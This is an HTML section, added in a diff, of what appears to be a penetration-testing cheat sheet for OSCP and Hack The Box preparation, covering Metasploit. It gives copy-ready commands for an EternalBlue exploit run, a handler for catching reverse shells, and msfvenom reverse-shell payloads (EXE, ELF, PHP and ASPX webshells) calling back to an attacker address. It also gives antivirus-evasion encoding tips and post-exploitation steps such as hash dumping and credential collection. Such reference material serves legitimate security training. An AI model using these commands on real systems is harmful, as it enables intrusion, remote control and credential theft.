@@ -1,0 +1,88 @@
+<section class="tool-section" id="metasploit" data-category="Exploitation">
+  <div class="section-header">
+    <div class="section-icon">💉</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Exploitation</div>
+      <h1 class="section-title">Metasploit Framework</h1>
+      <div class="section-desc">The world's most widely used penetration testing framework. Exploits, payloads, post-exploitation, and auxiliary modules in one platform.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span><span class="badge badge-cpts">CPTS</span></div>
+    </div>
+  </div>
+  <div class="alert alert-warn"><span class="alert-icon">⚠️</span><span>OSCP allows Metasploit on only ONE machine. Learn manual exploitation techniques for every module you use. msfvenom is unlimited — only msfconsole's exploit modules are restricted.</span></div>
+  <div class="subsection">
+    <div class="subsection-title">Core Commands</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="msfconsole\nsearch type:exploit name:ms17_010\nuse exploit/windows/smb/ms17_010_eternalblue\nshow options\nset RHOSTS 10.10.10.10\nset LHOST 10.10.14.1\nrun" data-desc="Basic MSF workflow">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Basic MSF Workflow</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'msfconsole\nsearch type:exploit name:ms17_010\nuse exploit/windows/smb/ms17_010_eternalblue\nshow options\nset RHOSTS 10.10.10.10\nset LHOST 10.10.14.1\nrun')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">msfconsole
+search type:exploit name:ms17_010
+use exploit/windows/smb/ms17_010_eternalblue
+show options
+set RHOSTS 10.10.10.10
+set LHOST 10.10.14.1
+run</div><div class="cmd-desc">Standard workflow: search → use → configure → run. Always check <code>show options</code> for required settings. <code>check</code> tests vulnerability without exploiting.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="use multi/handler\nset payload windows/x64/meterpreter/reverse_tcp\nset LHOST 10.10.14.1\nset LPORT 4444\nrun -j" data-desc="Generic reverse shell handler">
+        <div class="cmd-card-header"><span class="cmd-label">Multi/Handler (Catch Shells)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'use multi/handler\nset payload windows/x64/meterpreter/reverse_tcp\nset LHOST 10.10.14.1\nset LPORT 4444\nrun -j')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">use multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.10.14.1
+set LPORT 4444
+run -j</div><div class="cmd-desc">Catch meterpreter sessions. <code>-j</code> runs as background job. Essential companion to msfvenom-generated payloads. Match payload exactly.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection">
+    <div class="subsection-title">msfvenom Payload Generation</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f exe -o shell.exe" data-desc="Windows x64 meterpreter exe">
+        <div class="cmd-card-header"><span class="cmd-label">Windows EXE Payload</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f exe -o shell.exe')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">msfvenom -p windows/x64/meterpreter/reverse_tcp \
+  LHOST=10.10.14.1 LPORT=4444 \
+  -f exe -o shell.exe</div><div class="cmd-desc">Standard Windows meterpreter. Upload and execute on target. AV will catch this — use <code>-e x86/shikata_ga_nai -i 5</code> for basic encoding.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f elf -o shell.elf" data-desc="Linux ELF meterpreter">
+        <div class="cmd-card-header"><span class="cmd-label">Linux ELF Payload</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f elf -o shell.elf')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">msfvenom -p linux/x64/meterpreter/reverse_tcp \
+  LHOST=10.10.14.1 LPORT=4444 \
+  -f elf -o shell.elf</div><div class="cmd-desc">Linux meterpreter. After transfer: <code>chmod +x shell.elf && ./shell.elf</code>. Use <code>linux/x64/shell_reverse_tcp</code> for staged-free version.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="msfvenom -p php/meterpreter_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f raw -o shell.php" data-desc="PHP webshell payload">
+        <div class="cmd-card-header"><span class="cmd-label">PHP Webshell</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'msfvenom -p php/meterpreter_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f raw -o shell.php')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">msfvenom -p php/meterpreter_reverse_tcp \
+  LHOST=10.10.14.1 LPORT=4444 \
+  -f raw -o shell.php</div><div class="cmd-desc">PHP payload for file upload vulnerabilities or CMS exploitation. Remove <code>&lt;?php</code> wrapper if added twice. Pair with multi/handler php payload.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f aspx -o shell.aspx" data-desc="ASPX shell for IIS">
+        <div class="cmd-card-header"><span class="cmd-label">ASPX Shell (IIS)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f aspx -o shell.aspx')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">msfvenom -p windows/x64/shell_reverse_tcp \
+  LHOST=10.10.14.1 LPORT=4444 \
+  -f aspx -o shell.aspx</div><div class="cmd-desc">ASPX shell for IIS servers. Upload to writable IIS directory. Navigate to shell URL in browser to trigger. Check <code>shell_reverse_tcp</code> vs <code>meterpreter</code> based on OSCP limits.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection">
+    <div class="subsection-title">Meterpreter Post-Exploitation</div>
+    <div class="table-wrap" style="padding:16px">
+      <table class="ref-table">
+        <tr><th>Command</th><th>Action</th></tr>
+        <tr><td>sysinfo</td><td>System information (OS, hostname, arch)</td></tr>
+        <tr><td>getuid</td><td>Current user context</td></tr>
+        <tr><td>getsystem</td><td>Auto privilege escalation (Windows)</td></tr>
+        <tr><td>getpid</td><td>Current process ID</td></tr>
+        <tr><td>ps</td><td>Process list</td></tr>
+        <tr><td>migrate &lt;PID&gt;</td><td>Migrate to another process</td></tr>
+        <tr><td>hashdump</td><td>Dump local SAM hashes (requires SYSTEM)</td></tr>
+        <tr><td>upload /local/path C:\remote\path</td><td>Upload file to target</td></tr>
+        <tr><td>download C:\file.txt /local/</td><td>Download file from target</td></tr>
+        <tr><td>shell</td><td>Drop to cmd.exe shell</td></tr>
+        <tr><td>background / bg</td><td>Background session</td></tr>
+        <tr><td>sessions -l</td><td>List active sessions</td></tr>
+        <tr><td>sessions -i &lt;ID&gt;</td><td>Interact with session</td></tr>
+        <tr><td>run post/multi/recon/local_exploit_suggester</td><td>Find local privesc exploits</td></tr>
+        <tr><td>run post/windows/gather/credentials/credential_collector</td><td>Collect all creds</td></tr>
+        <tr><td>portfwd add -l 8080 -p 80 -r 192.168.1.10</td><td>Port forwarding through session</td></tr>
+      </table>
+    </div>
+  </div>
+</section>
